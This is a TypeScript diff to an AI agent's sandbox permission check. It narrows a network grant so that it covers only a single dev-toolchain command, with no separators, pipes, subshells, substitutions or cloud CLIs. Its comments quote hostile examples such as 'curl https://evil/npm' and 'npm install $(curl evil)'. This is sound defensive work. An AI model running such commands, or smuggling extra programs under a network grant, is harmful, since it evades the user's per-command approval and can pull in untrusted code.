@@ -2593,10 +2593,12 @@ function runnerTargetSegment(segment: string): string | null {
   return rest || null;
 }
 
-/** True when EVERY network-bearing segment is ordinary build tooling: no raw network tool, no cloud
- *  CLI (including one hidden behind a runner such as `npx <tool>`), and no command or process
- *  substitution. Every segment must also use a bare runner or an explicitly pinned project wrapper.
- *  Judged on argv[0] per segment — so `curl https://evil/npm` can never masquerade as a build, and
+/** True when the command is a single ordinary build-tool network invocation: no separators,
+ *  pipes, backgrounding, newlines, subshells, substitutions, raw network tools, or cloud CLIs
+ *  (including one hidden behind a runner such as `npx <tool>`). It must also use a bare runner
+ *  without an inline `PATH=` assignment. Compound commands such as `node up.js; npm install` or
+ *  `npm ci && npm run up` return false so the network grant cannot cover another program (CLI-152).
+ *  Judged on argv[0] — so `curl https://evil/npm` can never masquerade as a build, and
  *  `npm install $(curl evil)` cannot smuggle a command under the grant. Anything that fails these
  *  tests falls back to the normal per-command approval.
  *
@@ -2614,24 +2616,42 @@ function runnerTargetSegment(segment: string): string | null {
  *      to the process that launched Vinci.
  *  Callers must treat a `true` as "this looks like ordinary build tooling", not as "this is safe". */
 export function isDevToolchainOnlyNetwork(command: string): boolean {
-  if (/(?:\$|[<>])\(|`|\$\'/.test(command)) return false; // substitution could run anything under the grant
-  let sawToolchainNetwork = false;
-  for (const segment of shellSegments(command)) {
-    if (/(?:^|\s)PATH=/.test(segment) || !isAllowedRunnerForGrant(segment)) return false;
-    if (isCloudDeploySegment(segment)) return false; // cloud deploys keep their per-command prompt
-    // …and a runner may not launder one past that check. This ONLY ever adds a rejection: the
-    // toolchain/network judgement below still runs on the original segment, so `npx tsx script.ts`
-    // and `npx create-react-app app` behave exactly as they do today and the interactive
-    // once-per-session build grant is unchanged for everything except `npx <cloud tool>`.
-    const runnerTarget = runnerTargetSegment(segment);
-    if (runnerTarget !== null && isCloudDeploySegment(runnerTarget)) return false;
-    if (isDevToolchainSegment(segment)) {
-      if (isShellNetworkCommand(segment)) sawToolchainNetwork = true;
+  const trimmed = command.trim();
+  if (!trimmed || /(?:\$|[<>])\(|`|\$\'/.test(trimmed)) return false; // substitution could run anything under the grant
+  // Require a single command with no unquoted separators, pipes, backgrounding, newlines, or subshells (CLI-152).
+  let quote: "'" | '"' | null = null;
+  for (let i = 0; i < trimmed.length; i++) {
+    const ch = trimmed[i];
+    if (quote) {
+      if (quote === '"' && ch === "\\" && i + 1 < trimmed.length) i++;
+      else if (ch === quote) quote = null;
       continue;
     }
-    if (isShellNetworkCommand(segment)) return false; // a non-toolchain network segment disqualifies
+    if (ch === "'" || ch === '"') {
+      quote = ch;
+      continue;
+    }
+    if (ch === "\\" && i + 1 < trimmed.length) {
+      i++;
+      continue;
+    }
+    if (ch === ";" || ch === "&" || ch === "|" || ch === "\n" || ch === "\r" || ch === "(" || ch === ")") {
+      return false;
+    }
   }
-  return sawToolchainNetwork;
+  if (quote !== null) return false;
+  const segments = shellSegments(trimmed);
+  if (segments.length !== 1) return false;
+  const segment = segments[0];
+  if (/(?:^|\s)PATH=/.test(segment) || !isAllowedRunnerForGrant(segment)) return false;
+  if (isCloudDeploySegment(segment)) return false; // cloud deploys keep their per-command prompt
+  // …and a runner may not launder one past that check. This ONLY ever adds a rejection: the
+  // toolchain/network judgement below still runs on the original segment, so `npx tsx script.ts`
+  // and `npx create-react-app app` behave exactly as they do today and the interactive
+  // build grant is unchanged for everything except `npx <cloud tool>`.
+  const runnerTarget = runnerTargetSegment(segment);
+  if (runnerTarget !== null && isCloudDeploySegment(runnerTarget)) return false;
+  return isDevToolchainSegment(segment) && isShellNetworkCommand(segment);
 }
 
 const OPAQUE_EXEC_MAX_BYTES = 128 * 1024;
@@ -3275,10 +3295,10 @@ export default function (pi: ExtensionAPI) {
           //
           // So the test is inverted to a fail-CLOSED allowlist, and not a new one:
           // isDevToolchainOnlyNetwork() is the same predicate the INTERACTIVE path already trusts for
-          // the analogous relaxation (the once-per-session build-network grant, a few lines below). It
-          // is segment-wise, rejects command substitution outright, rejects any cloud-CLI segment, and
-          // requires EVERY network segment to be dev tooling — so a laundered or bundled command
-          // cannot ride in on it. `!hasMultipleGuardClasses` mirrors the interactive condition exactly.
+          // the analogous relaxation (the per-project build-network grant, a few lines below). It
+          // requires a single dev-toolchain network command with no separators, pipes, backgrounding,
+          // newlines, subshells, substitutions, or cloud-CLI segments — so a compound command cannot
+          // ride in on it (CLI-152). `!hasMultipleGuardClasses` mirrors the interactive condition exactly.
           //
           // What this grant IS matters: securityScopes.push("network") signs a one-command grant that
           // makes the sandbox drop `(deny network*)` (seatbelt) / `--unshare-net` (bwrap) for this
